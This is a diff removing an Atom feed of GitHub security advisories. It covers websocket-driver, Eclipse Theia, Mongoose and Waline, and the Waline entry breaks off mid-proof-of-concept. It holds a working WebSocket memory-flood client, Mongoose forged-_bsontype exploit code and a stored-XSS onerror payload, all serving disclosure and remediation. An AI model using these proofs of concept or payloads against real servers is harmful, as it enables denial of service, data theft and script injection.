-  console.log('ArrayBuffers (MiB): ' + MiB)
-}, 1000)
-</code></pre>
-<p>This client connects and then sends 64 KiB chunks of input that consist of a single 1-byte fragment frame, padded out with pong frames. It sends this data continuously and never sends a final frame of the fragmented message:</p>
-<pre><code class="language-js">const { randomBytes } = require('crypto')
-const net = require('net')
-
-// masked frames, mask key 00 00 00 00
-let firstFragment = Buffer.from([0x01, 0x81, 0, 0, 0, 0, 0x61]) // text, FIN = 0, 1 byte
-let continuation = Buffer.from([0x00, 0x81, 0, 0, 0, 0, 0x61]) // FIN = 0, 1 byte
-
-function pong () {
-  return Buffer.concat([Buffer.from([0x8a, 0xfd, 0, 0, 0, 0]), randomBytes(125)])
-}
-
-// 1 continuation fragment + 500 pongs = about one 64 KiB socket read
-let unit = Buffer.concat([continuation, ...Array.from({ length: 500 }, pong)])
-
-let socket = net.connect(5107, '127.0.0.1')
-socket.on('error', () =&gt; {})
-
-socket.write(
-  'GET / HTTP/1.1\r\n' +
-  'Host: 127.0.0.1\r\n' +
-  'Connection: Upgrade\r\n' +
-  'Upgrade: websocket\r\n' +
-  `Sec-WebSocket-Key: ${btoa('the sample nonce')}\r\n` +
-  'Sec-WebSocket-Version: 13\r\n' +
-  '\r\n'
-)
-
-socket.once('data', () =&gt; {
-  socket.write(firstFragment)
-  let flood = () =&gt; {
-    while (socket.write(unit)) {}
-    socket.once('drain', flood)
-  }
-  flood()
-})
-</code></pre>
-<p>When running both of these, the server's memory use is observed to increase indefinitely. After patching, it remains at a low stable level.</p>
-<h3 id="impact">Impact</h3>
-<p>A server using <code>websocket-driver</code> can be forced to retain unneeded <code>Buffer</code> objects in memory indefinitely by an unauthenticated remote client, causing it to run out of memory and crash.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/faye/websocket-driver-node/security/advisories/GHSA-j7r2-xppq-m353">https://github.com/faye/websocket-driver-node/security/advisories/GHSA-j7r2-xppq-m353</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-140000">https://nvd.nist.gov/vuln/detail/CVE-2026-140000</a></li>
-<li><a href="https://github.com/faye/websocket-driver-node/commit/93c3c5fc43e40726eaa3c25d13d200f0ec12cfed">https://github.com/faye/websocket-driver-node/commit/93c3c5fc43e40726eaa3c25d13d200f0ec12cfed</a></li>
-<li><a href="https://github.com/advisories/GHSA-j7r2-xppq-m353">https://github.com/advisories/GHSA-j7r2-xppq-m353</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-j7r2-xppq-m353</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-03T02:45:03.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[@theia/request] Eclipse Theia: SSRF and internal response disclosure via request-service RPC]]></title>
-        <id>https://github.com/advisories/GHSA-2m57-xxmh-v696</id>
-        <link href="https://github.com/advisories/GHSA-2m57-xxmh-v696"/>
-        <updated>2026-12-03T01:14:24.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
-<p>A client that can reach the standard browser-facing <code>/services</code> messaging endpoint can invoke the <code>/services/request-service</code> RPC with an attacker-controlled URL. The Theia backend performs the HTTP request server-side via <code>BackendRequestFacade</code> (<code>packages/core/src/node/request/backend-request-facade.ts</code>) and returns the full response body, base64-encoded via <code>RequestContext.compress</code>, back to the caller.</p>
-<p>Because the destination URL is neither validated nor allowlisted, this is a classic Server-Side Request Forgery (SSRF). In deployments where the Theia service connection is reachable by untrusted users, a remote attacker can:</p>
-<ul>
-<li>Send HTTP requests to <code>localhost</code> or other backend-reachable hosts that are intentionally not exposed to the browser network boundary.</li>
-<li>Read responses from internal HTTP endpoints (administrative interfaces, cloud instance metadata services, internal APIs, etc.).</li>
-<li>Probe internal network topology by observing response status codes and timing.</li>
-</ul>
-<p>The vulnerability is reachable through the standard Theia frontend/backend connection; no special configuration is required for the affected RPC to be exposed.</p>
-<p><strong>Who is impacted:</strong> Any Theia-based product or deployment where the backend's <code>/services</code> connection is reachable by users who should not be able to send arbitrary HTTP requests from the backend host (for example, multi-tenant or publicly-reachable Theia deployments, or single-user deployments where the backend port is exposed).</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Until a patched release is available, deployers can mitigate exposure by some combination of:</p>
-<ul>
-<li><strong>Restrict network access to the Theia backend.</strong> Do not expose the backend port to untrusted networks; place it behind authentication or a trusted reverse proxy.</li>
-<li><strong>Block the RPC at the proxy layer.</strong> If a reverse proxy is in front of Theia, reject or filter messages targeting the <code>/services/request-service</code> path on the websocket/JSON-RPC channel.</li>
-<li><strong>Treat all users with access to the Theia connection as trusted.</strong> This vulnerability is most impactful in multi-tenant or anonymous-access deployments; single-user local development is lower risk.</li>
-<li><strong>Run the Theia backend with restricted egress.</strong> Use host- or network-level firewall rules to deny the backend process outbound access to localhost and internal subnets.</li>
-</ul>
-<h3 id="resources">Resources</h3>
-<ul>
-<li>Affected code:<ul>
-<li><code>packages/core/src/node/backend-application-module.ts</code> (registers the <code>/services/request-service</code> connection handler)</li>
-<li><code>packages/core/src/node/request/backend-request-facade.ts</code> (<code>BackendRequestFacade.request</code> forwards the caller-supplied URL without validation)</li>
-<li><code>dev-packages/request/src/common-request-service.ts</code> (defines <code>REQUEST_SERVICE_PATH</code> and the <code>RequestService</code> interface)</li>
-<li><code>packages/core/src/browser/frontend-application-module.ts</code> and <code>packages/core/src/browser/request/browser-request-service.ts</code> (frontend side that exercises the same RPC)</li>
-</ul>
-</li>
-<li>CWE-918: <a href="https://cwe.mitre.org/data/definitions/918.html">https://cwe.mitre.org/data/definitions/918.html</a></li>
-</ul>
-<h3 id="credits">Credits</h3>
-<p>Joint disclosure. Credit all five reporters:</p>
-<ul>
-<li><a href="mailto:ziyue0530@gmail.com">ziyue0530@gmail.com</a> (Ziyue), <a href="https://zyy0530.github.io/">https://zyy0530.github.io/</a>, GH user <a href="https://github.com/Zyy0530">Zyy0530</a></li>
-<li><a href="mailto:2459406270@qq.com">2459406270@qq.com</a> (Chenchen), <a href="https://7thparkk.github.io/">https://7thparkk.github.io/</a>, GH user <a href="https://github.com/7thParkk">7thParkk</a></li>
-<li><a href="mailto:cshe0476@uni.sydney.edu.au">cshe0476@uni.sydney.edu.au</a> (Strick), <a href="https://str1ckl4nd.github.io/">https://str1ckl4nd.github.io/</a>, GH user <a href="https://github.com/Str1ckl4nd">Str1ckl4nd</a></li>
-<li><a href="mailto:liyi.zhou@sydney.edu.au">liyi.zhou@sydney.edu.au</a> (Liyi), <a href="https://lzhou1110.github.io/">https://lzhou1110.github.io/</a>, GH user <a href="https://github.com/lzhou1110">lzhou1110</a></li>
-<li><a href="mailto:chng0012@uni.sydney.edu.au">chng0012@uni.sydney.edu.au</a> (Maurice), <a href="http://maurice.busystar.org/">http://maurice.busystar.org/</a>, GH user <a href="https://github.com/mauriceng98">mauriceng98</a></li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/eclipse-theia/theia/security/advisories/GHSA-2m57-xxmh-v696">https://github.com/eclipse-theia/theia/security/advisories/GHSA-2m57-xxmh-v696</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-10055">https://nvd.nist.gov/vuln/detail/CVE-2026-10055</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d">https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/releases/tag/v1.73.0">https://github.com/eclipse-theia/theia/releases/tag/v1.73.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-2m57-xxmh-v696">https://github.com/advisories/GHSA-2m57-xxmh-v696</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-2m57-xxmh-v696</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-03T01:14:23.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[@theia/core] Eclipse Theia: SSRF and internal response disclosure via request-service RPC]]></title>
-        <id>https://github.com/advisories/GHSA-2m57-xxmh-v696</id>
-        <link href="https://github.com/advisories/GHSA-2m57-xxmh-v696"/>
-        <updated>2026-12-03T01:14:24.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
-<p>A client that can reach the standard browser-facing <code>/services</code> messaging endpoint can invoke the <code>/services/request-service</code> RPC with an attacker-controlled URL. The Theia backend performs the HTTP request server-side via <code>BackendRequestFacade</code> (<code>packages/core/src/node/request/backend-request-facade.ts</code>) and returns the full response body, base64-encoded via <code>RequestContext.compress</code>, back to the caller.</p>
-<p>Because the destination URL is neither validated nor allowlisted, this is a classic Server-Side Request Forgery (SSRF). In deployments where the Theia service connection is reachable by untrusted users, a remote attacker can:</p>
-<ul>
-<li>Send HTTP requests to <code>localhost</code> or other backend-reachable hosts that are intentionally not exposed to the browser network boundary.</li>
-<li>Read responses from internal HTTP endpoints (administrative interfaces, cloud instance metadata services, internal APIs, etc.).</li>
-<li>Probe internal network topology by observing response status codes and timing.</li>
-</ul>
-<p>The vulnerability is reachable through the standard Theia frontend/backend connection; no special configuration is required for the affected RPC to be exposed.</p>
-<p><strong>Who is impacted:</strong> Any Theia-based product or deployment where the backend's <code>/services</code> connection is reachable by users who should not be able to send arbitrary HTTP requests from the backend host (for example, multi-tenant or publicly-reachable Theia deployments, or single-user deployments where the backend port is exposed).</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>Until a patched release is available, deployers can mitigate exposure by some combination of:</p>
-<ul>
-<li><strong>Restrict network access to the Theia backend.</strong> Do not expose the backend port to untrusted networks; place it behind authentication or a trusted reverse proxy.</li>
-<li><strong>Block the RPC at the proxy layer.</strong> If a reverse proxy is in front of Theia, reject or filter messages targeting the <code>/services/request-service</code> path on the websocket/JSON-RPC channel.</li>
-<li><strong>Treat all users with access to the Theia connection as trusted.</strong> This vulnerability is most impactful in multi-tenant or anonymous-access deployments; single-user local development is lower risk.</li>
-<li><strong>Run the Theia backend with restricted egress.</strong> Use host- or network-level firewall rules to deny the backend process outbound access to localhost and internal subnets.</li>
-</ul>
-<h3 id="resources">Resources</h3>
-<ul>
-<li>Affected code:<ul>
-<li><code>packages/core/src/node/backend-application-module.ts</code> (registers the <code>/services/request-service</code> connection handler)</li>
-<li><code>packages/core/src/node/request/backend-request-facade.ts</code> (<code>BackendRequestFacade.request</code> forwards the caller-supplied URL without validation)</li>
-<li><code>dev-packages/request/src/common-request-service.ts</code> (defines <code>REQUEST_SERVICE_PATH</code> and the <code>RequestService</code> interface)</li>
-<li><code>packages/core/src/browser/frontend-application-module.ts</code> and <code>packages/core/src/browser/request/browser-request-service.ts</code> (frontend side that exercises the same RPC)</li>
-</ul>
-</li>
-<li>CWE-918: <a href="https://cwe.mitre.org/data/definitions/918.html">https://cwe.mitre.org/data/definitions/918.html</a></li>
-</ul>
-<h3 id="credits">Credits</h3>
-<p>Joint disclosure. Credit all five reporters:</p>
-<ul>
-<li><a href="mailto:ziyue0530@gmail.com">ziyue0530@gmail.com</a> (Ziyue), <a href="https://zyy0530.github.io/">https://zyy0530.github.io/</a>, GH user <a href="https://github.com/Zyy0530">Zyy0530</a></li>
-<li><a href="mailto:2459406270@qq.com">2459406270@qq.com</a> (Chenchen), <a href="https://7thparkk.github.io/">https://7thparkk.github.io/</a>, GH user <a href="https://github.com/7thParkk">7thParkk</a></li>
-<li><a href="mailto:cshe0476@uni.sydney.edu.au">cshe0476@uni.sydney.edu.au</a> (Strick), <a href="https://str1ckl4nd.github.io/">https://str1ckl4nd.github.io/</a>, GH user <a href="https://github.com/Str1ckl4nd">Str1ckl4nd</a></li>
-<li><a href="mailto:liyi.zhou@sydney.edu.au">liyi.zhou@sydney.edu.au</a> (Liyi), <a href="https://lzhou1110.github.io/">https://lzhou1110.github.io/</a>, GH user <a href="https://github.com/lzhou1110">lzhou1110</a></li>
-<li><a href="mailto:chng0012@uni.sydney.edu.au">chng0012@uni.sydney.edu.au</a> (Maurice), <a href="http://maurice.busystar.org/">http://maurice.busystar.org/</a>, GH user <a href="https://github.com/mauriceng98">mauriceng98</a></li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/eclipse-theia/theia/security/advisories/GHSA-2m57-xxmh-v696">https://github.com/eclipse-theia/theia/security/advisories/GHSA-2m57-xxmh-v696</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-10055">https://nvd.nist.gov/vuln/detail/CVE-2026-10055</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d">https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/releases/tag/v1.73.0">https://github.com/eclipse-theia/theia/releases/tag/v1.73.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-2m57-xxmh-v696">https://github.com/advisories/GHSA-2m57-xxmh-v696</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-2m57-xxmh-v696</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-03T01:14:23.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[@theia/terminal] Theia WebSocket Origin Validation Bypass Enables Terminal Command Execution]]></title>
-        <id>https://github.com/advisories/GHSA-78g8-vm3p-97c6</id>
-        <link href="https://github.com/advisories/GHSA-78g8-vm3p-97c6"/>
-        <updated>2026-12-03T01:04:00.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
-<p>The Theia browser backend exposes privileged terminal RPC services over WebSocket (<code>/services/shell-terminal</code>, <code>/services/terminals/:id</code>) without service-level authentication or authorization. WebSocket origin validation in <code>@theia/core</code> is fail-open: connections are accepted when the <code>Origin</code> header is missing or when no <code>THEIA_HOSTS</code> allowlist is configured (the default).</p>
-<p>Additionally, the Socket.IO integration replaces the trusted <code>Origin</code> header with a client-supplied <code>fix-origin</code> header, which an attacker can control or omit entirely.</p>
-<p>A foreign-origin webpage can exploit this to:</p>
-<ol>
-<li>Connect to the <code>/services</code> WebSocket namespace from a cross-origin context</li>
-<li>Open the <code>shell-terminal</code> RPC channel and invoke terminal creation</li>
-<li>Connect to the resulting terminal data channel</li>
-<li>Execute arbitrary commands and read their output</li>
-</ol>
-<p>This affects both local development setups (drive-by attack when a user visits a malicious page) and hosted/tunneled deployments where the backend WebSocket is reachable without strong external authentication.</p>
-<p>Any user running Theia's browser application is impacted, regardless of whether <code>THEIA_HOSTS</code> is configured.</p>
-<p><strong>Affected code paths:</strong></p>
-<ul>
-<li><code>packages/core/src/node/hosting/ws-origin-validator.ts</code>: fail-open when <code>Origin</code> is absent or <code>THEIA_HOSTS</code> is unset</li>
-<li><code>packages/core/src/node/messaging/websocket-endpoint.ts</code>: overwrites <code>Origin</code> with attacker-controllable <code>fix-origin</code> header</li>
-<li><code>packages/terminal/src/node/terminal-backend-module.ts</code>: registers terminal RPC with no auth gate</li>
-<li><code>packages/terminal/src/node/shell-terminal-server.ts</code>: <code>create()</code> accepts remote-controlled options into PTY spawn</li>
-</ul>
-<h3 id="workarounds">Workarounds</h3>
-<ul>
-<li><strong>Set <code>THEIA_HOSTS</code></strong>: Configure the <code>THEIA_HOSTS</code> environment variable to a strict allowlist of expected <code>host:port</code> values (e.g., <code>THEIA_HOSTS=localhost:3000</code>). Note: this alone does not fully mitigate the issue due to the <code>fix-origin</code> header override, but it reduces the attack surface.</li>
-<li><strong>Network isolation</strong>: Do not expose the Theia backend to untrusted networks. Use a reverse proxy with proper authentication in front of the WebSocket endpoint.</li>
-<li><strong>Disable the terminal service</strong>: If terminal functionality is not required, exclude <code>@theia/terminal</code> from your Theia application build.</li>
-</ul>
-<h3 id="resources">Resources</h3>
-<ul>
-<li><a href="https://eclipse-csi.github.io/security-handbook/vulnerabilities/embargoes.html#developing-a-fix-under-an-embargo">Eclipse Foundation Security Handbook: Embargoes</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/tree/master/packages/core#environment-variables">Theia <code>THEIA_HOSTS</code> documentation</a></li>
-</ul>
-<h3 id="credit">Credit</h3>
-<ul>
-<li>[ANWAR AYOOB] : Anwar Ayoob (<code>@blackmask</code> on Eclipse GitLab, <a href="https://github.com/AnwarAyoob">https://github.com/AnwarAyoob</a> on GitHub):  finder</li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/eclipse-theia/theia/security/advisories/GHSA-78g8-vm3p-97c6">https://github.com/eclipse-theia/theia/security/advisories/GHSA-78g8-vm3p-97c6</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-10054">https://nvd.nist.gov/vuln/detail/CVE-2026-10054</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d">https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/releases/tag/v1.73.0">https://github.com/eclipse-theia/theia/releases/tag/v1.73.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-78g8-vm3p-97c6">https://github.com/advisories/GHSA-78g8-vm3p-97c6</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-78g8-vm3p-97c6</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-03T01:03:58.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[@theia/core] Theia WebSocket Origin Validation Bypass Enables Terminal Command Execution]]></title>
-        <id>https://github.com/advisories/GHSA-78g8-vm3p-97c6</id>
-        <link href="https://github.com/advisories/GHSA-78g8-vm3p-97c6"/>
-        <updated>2026-12-03T01:04:00.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
-<p>The Theia browser backend exposes privileged terminal RPC services over WebSocket (<code>/services/shell-terminal</code>, <code>/services/terminals/:id</code>) without service-level authentication or authorization. WebSocket origin validation in <code>@theia/core</code> is fail-open: connections are accepted when the <code>Origin</code> header is missing or when no <code>THEIA_HOSTS</code> allowlist is configured (the default).</p>
-<p>Additionally, the Socket.IO integration replaces the trusted <code>Origin</code> header with a client-supplied <code>fix-origin</code> header, which an attacker can control or omit entirely.</p>
-<p>A foreign-origin webpage can exploit this to:</p>
-<ol>
-<li>Connect to the <code>/services</code> WebSocket namespace from a cross-origin context</li>
-<li>Open the <code>shell-terminal</code> RPC channel and invoke terminal creation</li>
-<li>Connect to the resulting terminal data channel</li>
-<li>Execute arbitrary commands and read their output</li>
-</ol>
-<p>This affects both local development setups (drive-by attack when a user visits a malicious page) and hosted/tunneled deployments where the backend WebSocket is reachable without strong external authentication.</p>
-<p>Any user running Theia's browser application is impacted, regardless of whether <code>THEIA_HOSTS</code> is configured.</p>
-<p><strong>Affected code paths:</strong></p>
-<ul>
-<li><code>packages/core/src/node/hosting/ws-origin-validator.ts</code>: fail-open when <code>Origin</code> is absent or <code>THEIA_HOSTS</code> is unset</li>
-<li><code>packages/core/src/node/messaging/websocket-endpoint.ts</code>: overwrites <code>Origin</code> with attacker-controllable <code>fix-origin</code> header</li>
-<li><code>packages/terminal/src/node/terminal-backend-module.ts</code>: registers terminal RPC with no auth gate</li>
-<li><code>packages/terminal/src/node/shell-terminal-server.ts</code>: <code>create()</code> accepts remote-controlled options into PTY spawn</li>
-</ul>
-<h3 id="workarounds">Workarounds</h3>
-<ul>
-<li><strong>Set <code>THEIA_HOSTS</code></strong>: Configure the <code>THEIA_HOSTS</code> environment variable to a strict allowlist of expected <code>host:port</code> values (e.g., <code>THEIA_HOSTS=localhost:3000</code>). Note: this alone does not fully mitigate the issue due to the <code>fix-origin</code> header override, but it reduces the attack surface.</li>
-<li><strong>Network isolation</strong>: Do not expose the Theia backend to untrusted networks. Use a reverse proxy with proper authentication in front of the WebSocket endpoint.</li>
-<li><strong>Disable the terminal service</strong>: If terminal functionality is not required, exclude <code>@theia/terminal</code> from your Theia application build.</li>
-</ul>
-<h3 id="resources">Resources</h3>
-<ul>
-<li><a href="https://eclipse-csi.github.io/security-handbook/vulnerabilities/embargoes.html#developing-a-fix-under-an-embargo">Eclipse Foundation Security Handbook: Embargoes</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/tree/master/packages/core#environment-variables">Theia <code>THEIA_HOSTS</code> documentation</a></li>
-</ul>
-<h3 id="credit">Credit</h3>
-<ul>
-<li>[ANWAR AYOOB] : Anwar Ayoob (<code>@blackmask</code> on Eclipse GitLab, <a href="https://github.com/AnwarAyoob">https://github.com/AnwarAyoob</a> on GitHub):  finder</li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/eclipse-theia/theia/security/advisories/GHSA-78g8-vm3p-97c6">https://github.com/eclipse-theia/theia/security/advisories/GHSA-78g8-vm3p-97c6</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-10054">https://nvd.nist.gov/vuln/detail/CVE-2026-10054</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d">https://github.com/eclipse-theia/theia/commit/1635004f996d7a50fa7fb758563c29a63b900f2d</a></li>
-<li><a href="https://github.com/eclipse-theia/theia/releases/tag/v1.73.0">https://github.com/eclipse-theia/theia/releases/tag/v1.73.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-78g8-vm3p-97c6">https://github.com/advisories/GHSA-78g8-vm3p-97c6</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-78g8-vm3p-97c6</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-03T01:03:58.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[mongoose] Mongoose: Plain objects with a forged _bsontype bypass ObjectId and String casting, leaking and replaying data from other command]]></title>
-        <id>https://github.com/advisories/GHSA-rxm2-55pg-68q6</id>
-        <link href="https://github.com/advisories/GHSA-rxm2-55pg-68q6"/>
-        <updated>2026-12-03T00:29:57.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>From 6.3.5-6.13.12, Mongoose 6 decides whether a value is a BSON type by checking only its _bsontype property. A plain object such as {"_bsontype":"ObjectID","id":""} therefore passes the ObjectId cast. bson 4.x then writes no id bytes but still advances 12 bytes in its serialization buffer, so the value sent to MongoDB is whatever the previous command left at that offset. Request bodies, cookies and Express 4 query strings can all produce such an object. sanitizeFilter doesn’t catch it because it has no $ keys.</p>
-<h3 id="details">Details</h3>
-<p><code>lib/helpers/isBsonType.js</code> returned true for any object whose <code>_bsontype</code> matched. This led to three problems:</p>
-<ol>
-<li>Queries by id replay another request’s id. findById(forged) sends the <code>_id</code> from the last command with the same layout, such as another request’s <code>findById</code> on the same collection. Likewise, <code>findByIdAndDelete(forged)</code> and <code>findByIdAndUpdate(forged)</code> act on the document another request just modified with <code>findOneAndUpdate</code>. This works with <code>sanitizeFilter</code> on.</li>
-<li>Stored ObjectIds leak command bytes. <code>create()</code>, <code>$set</code> and other writes store 12 bytes of earlier commands, such as filter values and updated fields. Anyone who can read the document can read those bytes. This happens in the default configuration.</li>
-<li>Forged regexes on String paths. <code>{"_bsontype":"BSONRegExp","pattern":"^a","options":""}</code> passes the String query cast and is sent as a regular expression, bypassing sanitizeFilter.</li>
-</ol>
-<p><code>mongoose.isObjectIdOrHexString()</code> also returns true for the forged object.</p>
-<p>The fix makes <code>isBsonType()</code> ignore <code>_bsontype</code> when it is an own property. bson defines <code>_bsontype</code> on the prototype (except for the <code>Timestamp</code> class, which Mongoose does not check), so real bson values still pass.</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<pre><code class="language-javascript">mongoose.set('sanitizeFilter', true);
-const User = mongoose.model('User', new mongoose.Schema({ email: String, password: String }));
-const Comment = mongoose.model('Comment', new mongoose.Schema({ post: mongoose.ObjectId }));
-const alice = await User.create({ email: 'alice@example.com', password: 'S3cret' });
-const forged = () =&gt; JSON.parse('{"_bsontype":"ObjectID","id":""}');
-
-// 1. Query by id: replays the _id from the previous command
-await User.findById(alice._id); // another request
-await User.findById(forged()); // alice's document
-
-// 2. String path: forged BSONRegExp is sent as a regex
-await User.findOne({ password: JSON.parse('{"_bsontype":"BSONRegExp","pattern":"^S3","options":""}') }); // alice's document
-
-// 3. Stored value (default config): stores 12 bytes of the previous command
-await User.updateOne({ email: 'victim@example.com' }, { $set: { password: 'resetcode123' } }); // another request
-const c = await Comment.create({ post: forged() });
-(await Comment.findById(c._id)).post.id.toString('latin1'); // 'il\x00\x13\x00\x00\x00victi'
-</code></pre>
-<h3 id="impact">Impact</h3>
-<p>Applications on 6.3.5 to 6.13.12 are affected if they pass request values into queries or writes on ObjectId or String paths without checking that the values are primitive values. An attacker can:</p>
-<ol>
-<li>read, modify or delete documents that another request just accessed, even with sanitizeFilter, express-mongo-sanitize or mongo-sanitize enabled;</li>
-<li>read fragments of other requests’ database commands, such as emails, reset codes or API keys, by storing forged ObjectIds and reading them back;</li>
-<li>run regex matches against String fields despite sanitizeFilter.</li>
-</ol>
-<p>Workaround: check that request values are strings, or use <code>mongoose.isValidObjectId()</code>, before passing them to Mongoose.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/Automattic/mongoose/security/advisories/GHSA-rxm2-55pg-68q6">https://github.com/Automattic/mongoose/security/advisories/GHSA-rxm2-55pg-68q6</a></li>
-<li><a href="https://github.com/Automattic/mongoose/commit/61d7d7829716d4728d250aa0f0c712f318cf2aad">https://github.com/Automattic/mongoose/commit/61d7d7829716d4728d250aa0f0c712f318cf2aad</a></li>
-<li><a href="https://github.com/advisories/GHSA-rxm2-55pg-68q6">https://github.com/advisories/GHSA-rxm2-55pg-68q6</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-rxm2-55pg-68q6</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-03T00:29:57.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[@waline/client] Waline: UserList stored XSS via unescaped commenter fields]]></title>
-        <id>https://github.com/advisories/GHSA-7w94-hxwm-gg99</id>
-        <link href="https://github.com/advisories/GHSA-7w94-hxwm-gg99"/>
-        <updated>2026-12-02T22:34:41.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The <code>@waline/client</code> <code>UserList</code> widget builds its DOM by concatenating server-returned commenter fields directly into <code>root.innerHTML</code> with no HTML escaping.</p>
-<p>The commenter <code>nick</code> and <code>link</code> are stored and returned verbatim by the server (only the comment body is sanitized), and the <code>link</code> field is never sent to the spam filter.</p>
-<p>So an unauthenticated visitor who posts a comment with <code>link = x"&gt;&lt;img src=x onerror=...&gt;</code> achieves stored cross-site scripting that executes, with no interaction, in the browser of every visitor to a page that embeds the UserList widget.</p>
-<h3 id="details">Details</h3>
-<p><code>packages/client/src/widgets/userList.ts:106-133</code> builds <code>root.innerHTML</code> by concatenating <code>user.nick</code> (as element content at :117 and in the <code>aria-label</code>/<code>alt</code> attributes), <code>user.link</code> (in the <code>&lt;a href&gt;</code> and as content at :125), <code>user.avatar</code>, and <code>user.label</code>, all with no escaping. A commenter <code>link</code> of <code>x"&gt;&lt;img src=x onerror=...&gt;</code> breaks out of the <code>href</code> attribute and injects a live element.</p>
-<p><code>packages/client/src/widgets/recentComments.ts:73-78</code> has the identical unescaped-innerHTML pattern for <code>comment.nick</code>/<code>comment.url</code>, but it is NOT reachable as shipped: its client <code>getRecentComment</code> returns the wrapped <code>{errno,data}</code> object without unwrapping <code>.data</code>, so the <code>comments.length &gt; 0</code> guard is false and the widget renders nothing. The live sink is UserList.</p>
-<p>On the server the fields are never escaped:</p>
-<ul>
-<li><code>packages/server/src/logic/comment.js</code> validates only <code>url</code> and <code>comment</code> (both as strings); <code>nick</code> and <code>link</code> have no rule.</li>
-<li><code>packages/server/src/controller/comment.js</code> postAction stores <code>nick</code>/<code>link</code>/<code>url</code> verbatim (<code>:98-111</code>, <code>add(data)</code> <code>:215</code>), and <code>getRecentCommentList</code> (<code>:647-705</code>) returns them via <code>formatCmt</code>, which never HTML-escapes them.</li>
-<li><code>packages/server/src/controller/user.js:280-300</code> builds the UserList response for anonymous commenters by reading <code>{ nick, link }</code> straight off a comment row.</li>
-</ul>
-<p>Only <code>comment.comment</code> is sanitized (<code>controller/comment.js:55</code>, markdown-it -&gt; DOMPurify). <code>nick</code>, <code>link</code>, and <code>url</code> are the injection points.</p>
-<p>By default an anonymous comment is stored <code>status=approved</code> (<code>config.js:124</code> <code>audit</code> defaults to false). Akismet ships a built-in <code>DEFAULT_KEY</code>, so on a networked default server it is active and spam-filters an <code>&lt;img onerror&gt;</code> in <code>nick</code> or the comment body; the <code>link</code> field is never sent to Akismet, so it is the robust out-of-the-box injection point. The <code>nick</code> field fires when Akismet is disabled or unreachable.</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<ol>
-<li>As an anonymous user, post a comment via <code>POST /api/comment</code> with <code>link</code> set to the payload:</li>
-</ol>
-<pre><code>POST /api/comment
